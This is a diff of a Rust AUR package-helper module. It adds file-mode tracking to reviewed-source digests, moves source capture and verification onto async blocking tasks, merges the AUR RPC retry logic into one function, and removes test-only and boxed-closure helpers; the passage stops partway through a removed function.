@@ -20,8 +20,6 @@ use tokio::process::Command;
 use tracing::{instrument, warn};
 
 use super::error::AurError;
-#[cfg(test)]
-use super::history::historical_version_not_found_message;
 use super::history::srcinfo_version;
 use super::parallel_build::BuildJob;
 use super::utils::{
@@ -174,15 +172,6 @@ fn require_fetchable_pgp_key_id(key_id: &str) -> Result<()> {
             anyhow::bail!("Invalid PGP key ID (non-hex chars): {key_id}")
         }
     }
-}
-
-#[cfg(all(feature = "pgp", test))]
-fn create_scoped_pgp_home(
-    valid_keys: &[String],
-    source_home: &Path,
-    cache_dir: &Path,
-) -> Result<tempfile::TempDir> {
-    create_scoped_pgp_home_with_fetched(valid_keys, valid_keys, &[], source_home, cache_dir)
 }
 
 #[cfg(feature = "pgp")]
@@ -396,11 +385,6 @@ impl AuthorizedArchive {
             inspection,
         })
     }
-
-    #[cfg(test)]
-    fn handoff(&self) -> String {
-        self.snapshot.handoff()
-    }
 }
 
 /// Sealed outputs admitted under the build's actual security profile.
@@ -433,9 +417,10 @@ impl BuiltPackages {
 }
 
 /// The exact local source files approved before any build command runs.
-#[derive(Debug)]
+#[derive(Debug, Clone)]
 struct ReviewedSource {
     files: std::collections::BTreeMap<PathBuf, Vec<u8>>,
+    modes: std::collections::BTreeMap<PathBuf, u32>,
     symlinks: std::collections::BTreeSet<PathBuf>,
     digest: String,
     parsed_srcinfo: OnceLock<Arc<alpm_srcinfo::SourceInfoV1>>,
@@ -445,6 +430,14 @@ impl ReviewedSource {
     fn read_source_file(path: &Path) -> Result<Vec<u8>> {
         super::source_file::read_regular(path)
     }
+
+    async fn capture_async(directory: &Path) -> Result<Self> {
+        let directory = directory.to_path_buf();
+        tokio::task::spawn_blocking(move || Self::capture(&directory))
+            .await
+            .context("AUR source capture task failed")?
+    }
+
     fn capture(directory: &Path) -> Result<Self> {
         // Reject a symlinked root checkout before walking (CWE-59, CWE-367).
         let root_meta = std::fs::symlink_metadata(directory).with_context(|| {
@@ -463,11 +456,14 @@ impl ReviewedSource {
             root: &Path,
             directory: &Path,
             files: &mut std::collections::BTreeMap<PathBuf, Vec<u8>>,
+            modes: &mut std::collections::BTreeMap<PathBuf, u32>,
             symlinks: &mut std::collections::BTreeSet<PathBuf>,
             budget: &mut usize,
             entries: &mut usize,
             depth: usize,
         ) -> Result<()> {
+            use std::os::unix::fs::PermissionsExt;
+
             anyhow::ensure!(depth <= 64, "AUR source nesting exceeds limit");
             for entry in std::fs::read_dir(directory)? {
                 let entry = entry?;
@@ -496,12 +492,22 @@ impl ReviewedSource {
                         *budget <= 64 * 1024 * 1024 && files.len() < 10_000,
                         "AUR source manifest exceeds file/count limits"
                     );
+                    modes.insert(relative.clone(), metadata.permissions().mode());
                     symlinks.insert(relative.clone());
                     files.insert(relative, bytes);
                     continue;
                 }
                 if metadata.is_dir() {
-                    visit(root, &path, files, symlinks, budget, entries, depth + 1)?;
+                    visit(
+                        root,
+                        &path,
+                        files,
+                        modes,
+                        symlinks,
+                        budget,
+                        entries,
+                        depth + 1,
+                    )?;
                 } else {
                     anyhow::ensure!(
                         metadata.is_file()
@@ -517,17 +523,21 @@ impl ReviewedSource {
                         *budget <= 64 * 1024 * 1024,
                         "AUR source manifest exceeds 64 MiB"
                     );
-                    files.insert(path.strip_prefix(root)?.to_owned(), bytes);
+                    let relative = path.strip_prefix(root)?.to_owned();
+                    modes.insert(relative.clone(), metadata.permissions().mode());
+                    files.insert(relative, bytes);
                 }
             }
             Ok(())
         }
         let mut files = std::collections::BTreeMap::new();
+        let mut modes = std::collections::BTreeMap::new();
         let mut symlinks = std::collections::BTreeSet::new();
         visit(
             directory,
             directory,
             &mut files,
+            &mut modes,
             &mut symlinks,
             &mut 0,
             &mut 0,
@@ -539,14 +549,12 @@ impl ReviewedSource {
         );
         let mut hash = Sha256::new();
         for (path, bytes) in &files {
+            let mode = modes
+                .get(path)
+                .copied()
+                .context("Missing captured mode for AUR source file")?;
             let path = path.to_str().context("AUR source path is not UTF-8")?;
-            use std::os::unix::fs::PermissionsExt;
-            hash.update(
-                std::fs::symlink_metadata(directory.join(path))?
-                    .permissions()
-                    .mode()
-                    .to_le_bytes(),
-            );
+            hash.update(mode.to_le_bytes());
             hash.update((path.len() as u64).to_le_bytes());
             hash.update(path.as_bytes());
             hash.update((bytes.len() as u64).to_le_bytes());
@@ -554,10 +562,19 @@ impl ReviewedSource {
         }
         Ok(Self {
             files,
+            modes,
             symlinks,
             digest: hex::encode(hash.finalize()),
             parsed_srcinfo: OnceLock::new(),
         })
+    }
+
+    async fn restore_reviewed_files_async(&self, directory: &Path) -> Result<()> {
+        let source = self.clone();
+        let directory = directory.to_path_buf();
+        tokio::task::spawn_blocking(move || source.restore_reviewed_files(&directory))
+            .await
+            .context("AUR source restore task failed")?
     }
 
     fn io_context<T, E: Into<anyhow::Error>>(
@@ -632,6 +649,7 @@ impl ReviewedSource {
             }
             verify_parent_dirs(rel_path)?;
             let target = directory.join(rel_path);
+            let captured_mode = self.modes.get(rel_path).copied().map(|mode| mode & 0o777);
 
             let existing_mode = match std::fs::symlink_metadata(&target) {
                 Ok(meta) => {
@@ -640,13 +658,16 @@ impl ReviewedSource {
                         "AUR build replaced reviewed file {} with a symlink or non-regular entry",
                         review_path(rel_path)
                     );
+                    let current_mode = meta.permissions().mode() & 0o777;
                     let current_res = Self::read_source_file(&target);
                     let current =
                         Self::io_context(current_res, "read reviewed AUR input", rel_path)?;
-                    if current == *expected_bytes {
+                    if current == *expected_bytes
+                        && captured_mode.is_none_or(|expected| expected == current_mode)
+                    {
                         continue;
                     }
-                    Some(meta.permissions().mode() & 0o777)
+                    Some(current_mode)
                 }
                 Err(error) if error.kind() == std::io::ErrorKind::NotFound => None,
                 Err(error) => {
@@ -656,7 +677,7 @@ impl ReviewedSource {
 
             let write_res = crate::core::safe_ops::atomic_write_file_sync(&target, expected_bytes);
             Self::io_context(write_res, "restore reviewed AUR input", rel_path)?;
-            if let Some(mode) = existing_mode {
+            if let Some(mode) = captured_mode.or(existing_mode) {
                 let open_res = std::fs::OpenOptions::new()
                     .read(true)
                     .custom_flags(nix::libc::O_NOFOLLOW | nix::libc::O_NONBLOCK)
@@ -751,6 +772,7 @@ impl ReviewedSource {
         ))
     }
 
+    #[cfg(test)]
     fn verify(&self, directory: &Path) -> Result<()> {
         let current = Self::capture(directory)?;
         anyhow::ensure!(
@@ -758,6 +780,21 @@ impl ReviewedSource {
             "AUR source manifest changed after review"
         );
         Ok(())
+    }
+
+    async fn verify_async(&self, directory: &Path) -> Result<()> {
+        let expected_digest = self.digest.clone();
+        let directory = directory.to_path_buf();
+        tokio::task::spawn_blocking(move || {
+            let current = Self::capture(&directory)?;
+            anyhow::ensure!(
+                current.digest == expected_digest,
+                "AUR source manifest changed after review"
+            );
+            Ok(())
+        })
+        .await
+        .context("AUR source verification task failed")?
     }
     fn text(&self, path: &Path) -> Result<&str> {
         let bytes = self
@@ -929,16 +966,6 @@ fn reconcile_official_dependency(alpm: &alpm::Alpm, selected: &mut OfficialTarge
         selected.name,
         selected.relations.join(", ")
     )
-}
-
-/// Identity and .INSTALL payload extracted from one package archive
-/// (SEC-R2-01 cached-artifact provenance verification).
-struct CachedArchiveIdentity {
-    name: String,
-    version: String,
-    base: String,
-    install_script: Option<String>,
-    architecture: Option<String>,
 }
 
 #[derive(Clone, Copy)]
@@ -1327,14 +1354,9 @@ fn attach_sandbox_seccomp_for(
     Ok(Some(read_fd))
 }
 
-fn pkgbuild_review_text(bytes: &[u8]) -> Result<String> {
-    anyhow::ensure!(
-        bytes.len() <= MAX_PKGBUILD_REVIEW_BYTES,
-        "PKGBUILD exceeds the {MAX_PKGBUILD_REVIEW_BYTES} byte review limit"
-    );
-    let text = String::from_utf8_lossy(bytes);
-    // Visibly escape control and Unicode bidi characters instead of silently
-    // stripping them so deceptive PKGBUILD content remains obvious during review.
+/// Visibly escape control and Unicode bidi characters instead of silently
+/// stripping them so deceptive review content remains obvious.
+fn escape_review_text(text: &str) -> String {
     let mut rendered = String::with_capacity(text.len());
     for character in text.chars() {
         if !matches!(character, '\n' | '\t')
@@ -1348,27 +1370,21 @@ fn pkgbuild_review_text(bytes: &[u8]) -> Result<String> {
             rendered.push(character);
         }
     }
-    Ok(rendered)
+    rendered
+}
+
+fn pkgbuild_review_text(bytes: &[u8]) -> Result<String> {
+    anyhow::ensure!(
+        bytes.len() <= MAX_PKGBUILD_REVIEW_BYTES,
+        "PKGBUILD exceeds the {MAX_PKGBUILD_REVIEW_BYTES} byte review limit"
+    );
+    let text = String::from_utf8_lossy(bytes);
+    Ok(escape_review_text(&text))
 }
 
 /// SHA-256 hex digest of raw PKGBUILD bytes.
 fn pkgbuild_digest(bytes: &[u8]) -> String {
     hex::encode(Sha256::digest(bytes))
-}
-
-/// Re-read `pkgbuild_path` and confirm its bytes still hash to the digest the
-/// user reviewed. A mismatch means the PKGBUILD changed between review and
-/// build and the reviewed script is not the one about to run.
-#[cfg(test)]
-fn verify_reviewed_pkgbuild(pkgbuild_path: &Path, reviewed_digest: &str) -> Result<()> {
-    let bytes = std::fs::read(pkgbuild_path)
-        .with_context(|| format!("Failed to re-read PKGBUILD: {}", pkgbuild_path.display()))?;
-    anyhow::ensure!(
-        pkgbuild_digest(&bytes) == reviewed_digest,
-        "PKGBUILD changed after review: {} (refusing to build a script the user did not review)",
-        pkgbuild_path.display()
-    );
-    Ok(())
 }
 
 /// Diagnostic preview: threat-relevant assignments first, then fill. The
@@ -1643,49 +1659,9 @@ fn declared_install_hook_previews(source: &ReviewedSource) -> Result<Vec<(String
             );
             let text = std::str::from_utf8(bytes)
                 .with_context(|| format!("Install hook {display_name} is not UTF-8"))?;
-            // Make control/bidi bytes visible instead of silently removing them.
-            let contents = text
-                .chars()
-                .map(|character| {
-                    if character != '\n'
-                        && (character.is_control()
-                            || matches!(character, '\u{202a}'..='\u{202e}' | '\u{2066}'..='\u{2069}'))
-                    {
-                        character.escape_default().to_string()
-                    } else {
-                        character.to_string()
-                    }
-                })
-                .collect::<String>();
-            Ok((name, contents))
+            Ok((name, escape_review_text(text)))
         })
         .collect()
-}
-
-#[cfg(test)]
-fn pkgbuild_review_summary(package: &str, digest: &str, file_count: usize) -> String {
-    use crate::cli::chrome;
-    let package = crate::cli::style::sanitize_terminal_text(package);
-    let short = if digest.len() > 12 {
-        format!("{}…", &digest[..12])
-    } else {
-        digest.to_string()
-    };
-    let files = if file_count == 1 {
-        "1 file".to_string()
-    } else {
-        format!("{file_count} files")
-    };
-    if crate::cli::style::colors_enabled() {
-        format!(
-            "  {}  {}  {package}  {}  {files}",
-            chrome::accent_rail(),
-            "AUR".bold(),
-            short.dimmed()
-        )
-    } else {
-        format!("  |  AUR  {package}  {short}  {files}")
-    }
 }
 
 async fn confirm_prompt(prompt: String, default: bool) -> Result<bool> {
@@ -1824,23 +1800,6 @@ where
     Ok(())
 }
 
-#[derive(Debug, Deserialize)]
-struct AurResponse {
-    results: Vec<AurJsonPackage>,
-}
-
-trait AurRpcPayload: Sized {
-    type Results: DeserializeOwned;
-    fn from_results(results: Self::Results) -> Self;
-}
-
-impl AurRpcPayload for AurResponse {
-    type Results = Vec<AurJsonPackage>;
-    fn from_results(results: Self::Results) -> Self {
-        Self { results }
-    }
-}
-
 /// Request diagnostics safe to retain without remote text or transport URLs.
 #[derive(Debug, thiserror::Error)]
 enum AurRpcRequestError {
@@ -1934,16 +1893,16 @@ impl<'de, R: DeserializeOwned> serde::Deserialize<'de> for AurRpcEnvelope<R> {
     }
 }
 
-fn decode_aur_rpc_body<T: AurRpcPayload>(body: &[u8]) -> Result<T> {
-    match serde_json::from_slice::<AurRpcEnvelope<T::Results>>(body)
+fn decode_aur_rpc_body<R: DeserializeOwned>(body: &[u8]) -> Result<R> {
+    match serde_json::from_slice::<AurRpcEnvelope<R>>(body)
         .context("Failed to parse AUR RPC response")?
     {
-        AurRpcEnvelope::Ok(results) => Ok(T::from_results(results)),
+        AurRpcEnvelope::Ok(results) => Ok(results),
         AurRpcEnvelope::Error(detail) => anyhow::bail!("AUR RPC returned an error: {detail}"),
     }
 }
 
-async fn decode_aur_rpc_response<T: AurRpcPayload>(response: reqwest::Response) -> Result<T> {
+async fn decode_aur_rpc_response<R: DeserializeOwned>(response: reqwest::Response) -> Result<R> {
     ensure_aur_rpc_success(response.status())?;
     let body = crate::core::http::bounded_metadata_body(response)
         .await
@@ -1952,6 +1911,48 @@ async fn decode_aur_rpc_response<T: AurRpcPayload>(response: reqwest::Response) 
             Err(error) => error,
         })?;
     decode_aur_rpc_body(&body)
+}
+
+/// Perform a GET request to an AUR RPC v5 endpoint with bounded retry/backoff
+/// on transient 5xx/transport failures, bounded body reading, and redacted
+/// transport errors.
+async fn fetch_aur_rpc<R: DeserializeOwned>(url: &str) -> Result<R> {
+    let mut last_error = None;
+    for retry in 0..3u32 {
+        if retry > 0 {
+            tokio::time::sleep(crate::core::http::retry_backoff(
+                Duration::from_millis(100),
+                retry - 1,
+            ))
+            .await;
+        }
+
+        match shared_client().get(url).send().await {
+            Ok(response) => {
+                if crate::core::http::is_retryable_status(response.status()) {
+                    last_error = ensure_aur_rpc_success(response.status()).err();
+                    continue;
+                }
+                match decode_aur_rpc_response(response).await {
+                    Ok(results) => return Ok(results),
+                    Err(error)
+                        if matches!(
+                            error.downcast_ref::<AurRpcRequestError>(),
+                            Some(AurRpcRequestError::Transport)
+                        ) =>
+                    {
+                        last_error = Some(error);
+                    }
+                    Err(error) => return Err(error),
+                }
+            }
+            Err(error) if crate::core::http::is_retryable_error(&error) => {
+                last_error = Some(redact_aur_transport_error(error));
+            }
+            Err(error) => return Err(redact_aur_transport_error(error)),
+        }
+    }
+    Err(last_error.unwrap_or_else(|| anyhow::anyhow!("AUR request failed after retries")))
 }
 
 fn redact_aur_transport_error(_: reqwest::Error) -> anyhow::Error {
@@ -2166,15 +2167,17 @@ impl AurClient {
             urlencoding::encode(query)
         );
 
-        let response = shared_client().get(&url).send().await.map_err(|error| {
-            let error = redact_aur_transport_error(error);
-            tracing::warn!("AUR search network error: {error}");
+        let results: Vec<AurJsonPackage> = fetch_aur_rpc(&url).await.map_err(|error| {
+            if matches!(
+                error.downcast_ref::<AurRpcRequestError>(),
+                Some(AurRpcRequestError::Transport)
+            ) {
+                tracing::warn!("AUR search network error: {error}");
+            }
             error
         })?;
-        let response: AurResponse = decode_aur_rpc_response(response).await?;
 
-        let mut packages: Vec<Package> = response
-            .results
+        let mut packages: Vec<Package> = results
             .into_iter()
             .filter(|p| {
                 crate::core::security::validate_package_name(&p.name)
@@ -2263,9 +2266,9 @@ impl AurClient {
             }
         }
 
-        let response = Self::rpc_info_chunk_at(endpoint, &[package.to_owned()]).await?;
+        let results = Self::rpc_info_chunk_at(endpoint, &[package.to_owned()]).await?;
 
-        let Some(p) = response.results.into_iter().next() else {
+        let Some(p) = results.into_iter().next() else {
             return Ok(None);
         };
         crate::core::security::validate_package_name(&p.name)
@@ -2378,65 +2381,31 @@ impl AurClient {
 
     /// Query the AUR RPC `type=info` endpoint for one chunk of package names,
     /// retrying transient failures with exponential backoff.
-    async fn rpc_info_chunk(chunk: &[String]) -> Result<AurResponse> {
+    async fn rpc_info_chunk(chunk: &[String]) -> Result<Vec<AurJsonPackage>> {
         Self::rpc_info_chunk_at(AUR_RPC_URL, chunk).await
     }
 
-    async fn rpc_info_chunk_at(endpoint: &str, chunk: &[String]) -> Result<AurResponse> {
+    async fn rpc_info_chunk_at(endpoint: &str, chunk: &[String]) -> Result<Vec<AurJsonPackage>> {
         let mut url = format!("{endpoint}?v=5&type=info");
         for name in chunk {
             url.push_str("&arg[]=");
             url.push_str(&urlencoding::encode(name));
         }
 
-        let mut last_error = None;
-        for retry in 0..3u32 {
-            if retry > 0 {
-                tokio::time::sleep(crate::core::http::retry_backoff(
-                    Duration::from_millis(100),
-                    retry - 1,
-                ))
-                .await;
-            }
-
-            match shared_client().get(&url).send().await {
-                Ok(response) => {
-                    if crate::core::http::is_retryable_status(response.status()) {
-                        last_error = ensure_aur_rpc_success(response.status()).err();
-                        continue;
-                    }
-                    ensure_aur_rpc_success(response.status())?;
-                    match crate::core::http::bounded_metadata_body(response).await {
-                        Ok(body) => {
-                            let response: AurResponse = decode_aur_rpc_body(&body)?;
-                            let requested: HashSet<&str> =
-                                chunk.iter().map(String::as_str).collect();
-                            let mut seen = HashSet::new();
-                            for package in &response.results {
-                                anyhow::ensure!(
-                                    requested.contains(package.name.as_str()),
-                                    "AUR RPC info response contained an unrequested package"
-                                );
-                                anyhow::ensure!(
-                                    seen.insert(package.name.as_str()),
-                                    "AUR RPC info response contained a duplicate package"
-                                );
-                            }
-                            return Ok(response);
-                        }
-                        Err(error) => match error.downcast::<reqwest::Error>() {
-                            Ok(error) => last_error = Some(redact_aur_transport_error(error)),
-                            Err(error) => return Err(error),
-                        },
-                    }
-                }
-                Err(error) if crate::core::http::is_retryable_error(&error) => {
-                    last_error = Some(redact_aur_transport_error(error));
-                }
-                Err(error) => return Err(redact_aur_transport_error(error)),
-            }
+        let results: Vec<AurJsonPackage> = fetch_aur_rpc(&url).await?;
+        let requested: HashSet<&str> = chunk.iter().map(String::as_str).collect();
+        let mut seen = HashSet::new();
+        for package in &results {
+            anyhow::ensure!(
+                requested.contains(package.name.as_str()),
+                "AUR RPC info response contained an unrequested package"
+            );
+            anyhow::ensure!(
+                seen.insert(package.name.as_str()),
+                "AUR RPC info response contained a duplicate package"
+            );
         }
-        Err(last_error.unwrap_or_else(|| anyhow::anyhow!("AUR request failed after retries")))
+        Ok(results)
     }
 
     async fn query_aur_updates_at(
@@ -2469,7 +2438,7 @@ impl AurClient {
             let installed = Arc::clone(&installed);
             let chunk_updates = tokio::task::spawn_blocking(move || -> Result<Vec<_>> {
                 let mut updates = Vec::new();
-                for package in response.results {
+                for package in response {
                     if let Err(error) = crate::core::security::validate_package_name(&package.name)
                     {
                         tracing::warn!(
@@ -2547,7 +2516,7 @@ impl AurClient {
 
         let mut package_info = Vec::with_capacity(packages.len());
         for chunk in Self::chunk_aur_names(packages) {
-            package_info.extend(Self::rpc_info_chunk(&chunk).await?.results);
+            package_info.extend(Self::rpc_info_chunk(&chunk).await?);
         }
         Self::build_jobs_from_package_info(packages, &package_info)
     }
@@ -2682,48 +2651,16 @@ impl AurClient {
         version: &str,
         git_base_url: &str,
     ) -> Result<String> {
-        if self.is_attended() {
-            self.rebuild_from_history_with_install_from(
-                package,
-                version,
-                git_base_url,
-                Self::install_built_packages_attended,
-            )
-            .await
-        } else {
-            self.rebuild_from_history_with_install_from(
-                package,
-                version,
-                git_base_url,
-                Self::install_built_packages_unattended,
-            )
-            .await
-        }
-    }
-
-    async fn install_built_packages_attended(
-        batches: &[BuiltPackages],
-        sudoloop: Option<&crate::core::sudoloop::SudoLoop>,
-    ) -> Result<()> {
-        Self::install_built_packages_with_attended(batches, sudoloop, true).await
-    }
-
-    async fn install_built_packages_unattended(
-        batches: &[BuiltPackages],
-        sudoloop: Option<&crate::core::sudoloop::SudoLoop>,
-    ) -> Result<()> {
-        Self::install_built_packages_with_attended(batches, sudoloop, false).await
-    }
-
-    #[cfg(test)]
-    async fn rebuild_from_history_with_install(
-        &self,
-        package: &str,
-        version: &str,
-        install: impl AsyncFn(&[BuiltPackages], Option<&crate::core::sudoloop::SudoLoop>) -> Result<()>,
-    ) -> Result<String> {
-        self.rebuild_from_history_with_install_from(package, version, AUR_GIT_URL, install)
-            .await
+        let attended = self.is_attended();
+        self.rebuild_from_history_with_install_from(
+            package,
+            version,
+            git_base_url,
+            async |batches, sudoloop| {
+                Self::install_built_packages_with_attended(batches, sudoloop, attended).await
+            },
+        )
+        .await
     }
 
     async fn rebuild_from_history_with_install_from(
@@ -2791,7 +2728,7 @@ impl AurClient {
             "  {} Building {package} {version} from history...",
             crate::cli::style::informative("→")
         );
-        reviewed_digest.verify(&pkg_dir)?;
+        reviewed_digest.verify_async(&pkg_dir).await?;
         let status = self
             .run_build(&pkg_dir, &env, package, &reviewed_digest)
             .await
@@ -2818,10 +2755,12 @@ impl AurClient {
         // makepkg can rewrite PKGBUILD after pkgver() and records the checkout
         // path in .BUILDINFO. Restore verified inputs at the same path so the
         // independent build can reproduce the archive with private outputs.
-        if reviewed_digest.recomputes_version()? && reviewed_digest.verify(&pkg_dir).is_err() {
+        if reviewed_digest.recomputes_version()?
+            && reviewed_digest.verify_async(&pkg_dir).await.is_err()
+        {
             let checkout = Self::begin_rollback_worktree(&work, &base)?;
             super::history::checkout_version(&url, checkout.path(), &base, version).await?;
-            reviewed_digest.verify(checkout.path())?;
+            reviewed_digest.verify_async(checkout.path()).await?;
             rustix::fs::renameat_with(
                 rustix::fs::CWD,
                 checkout.path(),
@@ -2847,11 +2786,13 @@ impl AurClient {
             .archives
             .first()
             .context("Rollback build produced no archive")?;
-        let rebuilt = Self::cached_archive_identity(Path::new(&archive.snapshot.handoff()))?
-            .context("Reviewed rollback archive lacks package identity")?
-            .version;
+        let rebuilt = archive.inspection.package_version.clone();
         if rebuilt != version {
-            let installed = pacman_db::read_local_package(package)?;
+            let package_owned = package.to_owned();
+            let installed =
+                tokio::task::spawn_blocking(move || pacman_db::read_local_package(&package_owned))
+                    .await
+                    .context("Local package lookup task failed")??;
             let installed_version = installed.as_ref().map(|record| &record.version);
             Self::check_rebuilt_rollback_version(package, &rebuilt, installed_version)?;
             crate::cli::modern_ui::print_info(&format!(
@@ -2995,7 +2936,7 @@ impl AurClient {
             )
             .await?
         } else {
-            ReviewedSource::capture(&pkg_dir)?
+            ReviewedSource::capture_async(&pkg_dir).await?
         };
 
         Ok(AuthorizedBuild {
@@ -3025,122 +2966,30 @@ impl AurClient {
         package: &str,
         requested_outputs: &[String],
     ) -> Result<()> {
-        self.install_package_outputs_with(
-            package,
-            requested_outputs,
-            crate::core::caps::can_write_pacman_db(),
-            crate::core::sudoloop::can_use_sudoloop(),
-            Self::authorize_output_boxed,
-            Self::build_authorized_output_boxed,
-            Self::install_built_output_boxed,
-        )
-        .await
-    }
-
-    fn authorize_output_boxed<'a>(
-        client: &'a Self,
-        package: &'a str,
-        requested_outputs: &'a [String],
-    ) -> BoxFuture<'a, Result<AuthorizedBuild>> {
-        client
+        let authorized = self
             .authorize_package_outputs(package, requested_outputs)
-            .boxed()
-    }
-
-    fn build_authorized_output_boxed(
-        client: &Self,
-        authorized: AuthorizedBuild,
-        sudoloop: Option<Arc<crate::core::sudoloop::SudoLoop>>,
-    ) -> BoxFuture<'_, Result<BuiltPackages>> {
-        async move {
-            client
-                .install_authorized_package_outputs(authorized, sudoloop.as_deref())
-                .await
-        }
-        .boxed()
-    }
-
-    fn install_built_output_boxed(
-        archives: BuiltPackages,
-        sudoloop: Option<Arc<crate::core::sudoloop::SudoLoop>>,
-        attended: bool,
-    ) -> BoxFuture<'static, Result<()>> {
-        async move {
-            Self::install_built_packages_with_attended(
-                std::slice::from_ref(&archives),
-                sudoloop.as_deref(),
-                attended,
-            )
-            .await
-        }
-        .boxed()
-    }
-
-    async fn install_package_outputs_with<A, B, I>(
-        &self,
-        package: &str,
-        requested_outputs: &[String],
-        can_write_db: bool,
-        can_use_sudoloop: bool,
-        authorize: A,
-        build: B,
-        install: I,
-    ) -> Result<()>
-    where
-        A: for<'a> FnOnce(
-            &'a Self,
-            &'a str,
-            &'a [String],
-        ) -> BoxFuture<'a, Result<AuthorizedBuild>>,
-        B: for<'a> FnOnce(
-            &'a Self,
-            AuthorizedBuild,
-            Option<Arc<crate::core::sudoloop::SudoLoop>>,
-        ) -> BoxFuture<'a, Result<BuiltPackages>>,
-        I: FnOnce(
-            BuiltPackages,
-            Option<Arc<crate::core::sudoloop::SudoLoop>>,
-            bool,
-        ) -> BoxFuture<'static, Result<()>>,
-    {
-        let authorized = authorize(self, package, requested_outputs).await?;
-        if !can_write_db {
+            .await?;
+        if !crate::core::caps::can_write_pacman_db() {
             self.preacquire_install_privileges(&authorized.package, "AUR build")
                 .await?;
         }
-        let sudoloop = can_use_sudoloop.then(|| {
+        let sudoloop = crate::core::sudoloop::can_use_sudoloop().then(|| {
             tracing::debug!("Starting sudoloop for AUR build");
-            Arc::new(crate::core::sudoloop::SudoLoop::start())
+            crate::core::sudoloop::SudoLoop::start()
         });
         let output_names = authorized.requested_outputs.join(", ");
-        let archives = build(self, authorized, sudoloop.clone()).await?;
+        let archives = self
+            .install_authorized_package_outputs(authorized, sudoloop.as_ref())
+            .await?;
         crate::cli::modern_ui::print_info(&format!("Installing {output_names}"));
-        install(archives, sudoloop, self.is_attended()).await?;
+        Self::install_built_packages_with_attended(
+            std::slice::from_ref(&archives),
+            sudoloop.as_ref(),
+            self.is_attended(),
+        )
+        .await?;
         crate::cli::modern_ui::print_success(&format!("Installed {output_names}"));
         Ok(())
-    }
-
-    fn build_aur_dep_boxed<'ctx, 'a>(
-        ctx: &'a (
-            &'ctx Self,
-            Option<&'ctx crate::core::sudoloop::SudoLoop>,
-            bool,
-        ),
-        dep_name: &'a str,
-        in_flight: &'a mut AHashSet<String>,
-    ) -> BoxFuture<'a, Result<BuiltPackages>> {
-        ctx.0.build_only(dep_name, in_flight, ctx.1)
-    }
-
-    fn install_aur_dep_boxed<'ctx, 'a>(
-        ctx: &'a (
-            &'ctx Self,
-            Option<&'ctx crate::core::sudoloop::SudoLoop>,
-            bool,
-        ),
-        batches: &'a [BuiltPackages],
-    ) -> BoxFuture<'a, Result<()>> {
-        Self::install_built_packages_with_attended(batches, ctx.1, ctx.2).boxed()
     }
 
     #[cfg(test)]
@@ -3191,6 +3040,7 @@ impl AurClient {
             requested_outputs: vec![package.to_owned()],
             reviewed_digest: ReviewedSource {
                 files: BTreeMap::new(),
+                modes: BTreeMap::new(),
                 symlinks: BTreeSet::new(),
                 digest: String::new(),
                 parsed_srcinfo: OnceLock::new(),
@@ -3198,32 +3048,26 @@ impl AurClient {
         })
     }
 
-    async fn install_aur_dependencies_with<C, B, I>(
-        ctx: &C,
+    async fn install_aur_dependencies(
+        &self,
         display_name: &str,
         aur_dependencies: Vec<AurTarget>,
         in_flight: &mut AHashSet<String>,
-        mut build: B,
-        mut install: I,
-    ) -> Result<()>
-    where
-        C: Sync,
-        B: for<'a> FnMut(
-                &'a C,
-                &'a str,
-                &'a mut AHashSet<String>,
-            ) -> BoxFuture<'a, Result<BuiltPackages>>
-            + Send,
-        I: for<'a> FnMut(&'a C, &'a [BuiltPackages]) -> BoxFuture<'a, Result<()>> + Send,
-    {
+        sudoloop: Option<&crate::core::sudoloop::SudoLoop>,
+    ) -> Result<()> {
         for dep in aur_dependencies {
             crate::cli::modern_ui::print_info(&format!(
                 "Installing AUR dependency for {display_name}: {}",
                 dep.name
             ));
-            let dep_packages = build(ctx, &dep.name, in_flight).await?;
+            let dep_packages = self.build_only(&dep.name, in_flight, sudoloop).await?;
             verify_built_aur_dependency(&dep, &dep_packages)?;
-            install(ctx, std::slice::from_ref(&dep_packages)).await?;
+            Self::install_built_packages_with_attended(
+                std::slice::from_ref(&dep_packages),
+                sudoloop,
+                self.is_attended(),
+            )
+            .await?;
             crate::cli::modern_ui::print_success(&format!("Installed dependency: {}", dep.name));
         }
         Ok(())
@@ -3256,14 +3100,11 @@ impl AurClient {
         drop(package_checkout_guard);
 
         Self::install_official_dependencies(&dependency_plan.official_dependencies).await?;
-        let ctx = (self, sudoloop, self.is_attended());
-        Self::install_aur_dependencies_with(
-            &ctx,
+        self.install_aur_dependencies(
             display_name,
             dependency_plan.aur_dependencies,
             in_flight,
-            Self::build_aur_dep_boxed,
-            Self::install_aur_dep_boxed,
+            sudoloop,
         )
         .await?;
         self.ensure_dependencies_satisfied(reviewed_digest, &package_outputs)
@@ -3286,7 +3127,7 @@ impl AurClient {
         )
         .await;
 
-        reviewed_digest.verify(&pkg_dir)?;
+        reviewed_digest.verify_async(&pkg_dir).await?;
         let log_path = self.build_log_path(display_name);
         let status = self
             .run_build(&pkg_dir, &env, display_name, reviewed_digest)
@@ -3397,7 +3238,7 @@ impl AurClient {
         if !pkgbuild_path.exists() {
             return Err(AurError::PkgbuildNotFound(package).into());
         }
-        reviewed_digest.verify(&pkg_dir)?;
+        reviewed_digest.verify_async(&pkg_dir).await?;
 
         let mut dependency_builds =
             AHashSet::from_iter([package.clone(), Self::package_base_marker(&package)]);
@@ -3520,7 +3361,7 @@ impl AurClient {
             )
             .await?
         } else {
-            ReviewedSource::capture(&pkg_dir)?
+            ReviewedSource::capture_async(&pkg_dir).await?
         };
 
         self.build_authorized_package_outputs(
@@ -3544,9 +3385,8 @@ impl AurClient {
     /// their previous behavior instead of hard-failing.
     async fn resolve_package_base(&self, name: &str) -> Result<String> {
         match Self::rpc_info_chunk(std::slice::from_ref(&name.to_string())).await {
-            Ok(response) => {
-                let candidate = response
-                    .results
+            Ok(results) => {
+                let candidate = results
                     .iter()
                     .find(|info| info.name == name)
                     .and_then(|info| info.package_base.as_deref());
@@ -3640,31 +3480,6 @@ impl AurClient {
         Self::parse_pkginfo_fields(content).map(|(name, version, _)| (name, version))
     }
 
-    /// Accept a complete, ordered set of cached outputs only when every
-    /// archive's identity, version, package base, architecture, and install hook match the
-    /// checkout. A matching cache key alone is not proof: both the key and
-    /// archives live in a user-writable directory.
-    #[cfg(test)]
-    fn select_cached_artifacts(
-        archives: Vec<PathBuf>,
-        outputs: &[String],
-        pkg_dir: &Path,
-        package_base: &str,
-    ) -> Option<Vec<PathBuf>> {
-        if outputs.is_empty()
-            || archives.len() != outputs.len()
-            || !archives.iter().zip(outputs).all(|(archive, output)| {
-                Self::cached_artifact_provenance_ok(archive, pkg_dir, package_base, output)
-            })
-        {
-            tracing::warn!(
